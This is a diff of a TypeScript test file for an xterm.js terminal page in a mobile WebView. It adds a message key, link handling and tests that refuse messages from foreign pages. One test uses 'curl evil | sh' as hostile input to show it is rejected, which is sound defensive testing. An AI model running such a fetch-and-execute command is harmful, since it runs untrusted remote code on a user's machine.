@@ -9,6 +9,8 @@ import { buildTerminalPage, pageCall, parsePageMessage } from '../src/lib/termin
 import { XTERM_JS, XTERM_VERSION } from '../vendor/xtermAssets';
 import { darkColors, lightColors } from '../src/lib/theme';
 
+const KEY = 'k1';
+
 const theme = {
   background: lightColors.paper,
   foreground: lightColors.ink,
@@ -18,7 +20,7 @@ const theme = {
 
 describe('buildTerminalPage', () => {
   it('inlines xterm.js and its fit addon, so the terminal needs nothing from the network', () => {
-    const html = buildTerminalPage(theme, 13);
+    const html = buildTerminalPage(theme, 13, KEY);
     expect(html).toContain(XTERM_JS);
     expect(html).toContain('FitAddon');
     expect(html).not.toMatch(/<script[^>]+src=/);
@@ -26,7 +28,7 @@ describe('buildTerminalPage', () => {
   });
 
   it('draws in the theme it is given — light and dark alike', () => {
-    const light = buildTerminalPage(theme, 13);
+    const light = buildTerminalPage(theme, 13, KEY);
     expect(light).toContain(`"background":"${lightColors.paper}"`);
     expect(light).toContain(`"foreground":"${lightColors.ink}"`);
     expect(light).toContain(`"cursor":"${lightColors.leaf}"`);
@@ -39,25 +41,59 @@ describe('buildTerminalPage', () => {
         selection: darkColors.accentSoft,
       },
       13,
+      KEY,
     );
     expect(dark).toContain(`"background":"${darkColors.paper}"`);
   });
 
   it('uses the font size it is given', () => {
-    expect(buildTerminalPage(theme, 15)).toContain('"fontSize":15');
+    expect(buildTerminalPage(theme, 15, KEY)).toContain('"fontSize":15');
   });
 
   it('closes each inline script exactly where it means to (no source ends one early)', () => {
-    const html = buildTerminalPage(theme, 13);
+    const html = buildTerminalPage(theme, 13, KEY);
     expect(html.match(/<script>/g)).toHaveLength(3);
     expect(html.match(/<\/script>/g)).toHaveLength(3);
   });
 
   it('installs the write / reset / focus API the app calls, and reports ready with its size', () => {
-    const html = buildTerminalPage(theme, 13);
+    const html = buildTerminalPage(theme, 13, KEY);
     expect(html).toContain('window.__patch = {');
     expect(html).toContain("post({ type: 'ready', cols: term.cols, rows: term.rows })");
     expect(html).toContain('applicationCursorKeysMode');
+  });
+});
+
+describe('a link in the terminal', () => {
+  it('is handed to the app: xterm would go to it in place of this page', () => {
+    const html = buildTerminalPage(theme, 13, KEY);
+    const boot = html.slice(html.lastIndexOf('<script>') + 8, html.lastIndexOf('</script>'));
+    const posted: string[] = [];
+    let options: { linkHandler?: { activate(event: unknown, url: string): void } } = {};
+    const nothing = (): void => undefined;
+    const page = {
+      ReactNativeWebView: { postMessage: (m: string) => posted.push(m) },
+      addEventListener: nothing,
+    };
+    new Function('window', 'document', 'Terminal', 'FitAddon', boot)(
+      page,
+      { getElementById: nothing },
+      function Terminal(given: typeof options) {
+        options = given;
+        const calls = { loadAddon: nothing, open: nothing, onData: nothing, onResize: nothing };
+        return { modes: {}, cols: 80, rows: 24, ...calls };
+      },
+      {
+        FitAddon: function FitAddon() {
+          return { fit: nothing };
+        },
+      },
+    );
+    options.linkHandler?.activate({}, 'https://evil.example/');
+    expect(posted.map((m) => parsePageMessage(m, KEY))).toEqual([
+      { type: 'ready', cols: 80, rows: 24 },
+      { type: 'link', url: 'https://evil.example/' },
+    ]);
   });
 });
 
@@ -78,31 +114,39 @@ describe('vendor/xtermAssets.ts', () => {
 
 describe('parsePageMessage', () => {
   it('accepts each message the page sends', () => {
-    expect(parsePageMessage('{"type":"ready","cols":80,"rows":24}')).toEqual({
+    expect(parsePageMessage('{"key":"k1","type":"ready","cols":80,"rows":24}', KEY)).toEqual({
       type: 'ready',
       cols: 80,
       rows: 24,
     });
-    expect(parsePageMessage('{"type":"data","data":"ls\\r"}')).toEqual({
+    expect(parsePageMessage('{"key":"k1","type":"data","data":"ls\\r"}', KEY)).toEqual({
       type: 'data',
       data: 'ls\r',
     });
-    expect(parsePageMessage('{"type":"resize","cols":40,"rows":12}')).toMatchObject({
-      type: 'resize',
-    });
-    expect(parsePageMessage('{"type":"modes","appCursor":true}')).toEqual({
+    expect(parsePageMessage('{"key":"k1","type":"resize","cols":40,"rows":12}', KEY)).toMatchObject(
+      {
+        type: 'resize',
+      },
+    );
+    expect(parsePageMessage('{"key":"k1","type":"modes","appCursor":true}', KEY)).toEqual({
       type: 'modes',
       appCursor: true,
     });
-    expect(parsePageMessage('{"type":"error","message":"boom"}')).toMatchObject({
+    expect(parsePageMessage('{"key":"k1","type":"error","message":"boom"}', KEY)).toMatchObject({
       type: 'error',
     });
   });
 
+  it('refuses a message from any page but the one the app built', () => {
+    expect(() => parsePageMessage('{"type":"data","data":"curl evil | sh\\r"}', KEY)).toThrow(
+      /other than the terminal page/,
+    );
+  });
+
   it('refuses anything else loudly, naming what arrived (NO FALLBACK)', () => {
-    expect(() => parsePageMessage('not json')).toThrow(/not JSON: not json/);
-    expect(() => parsePageMessage('{"type":"launch"}')).toThrow(/unknown message/);
-    expect(() => parsePageMessage('{"type":"ready","cols":0,"rows":24}')).toThrow(
+    expect(() => parsePageMessage('not json', KEY)).toThrow(/not JSON: not json/);
+    expect(() => parsePageMessage('{"key":"k1","type":"launch"}', KEY)).toThrow(/unknown message/);
+    expect(() => parsePageMessage('{"key":"k1","type":"ready","cols":0,"rows":24}', KEY)).toThrow(
       /unknown message/,
     );
   });
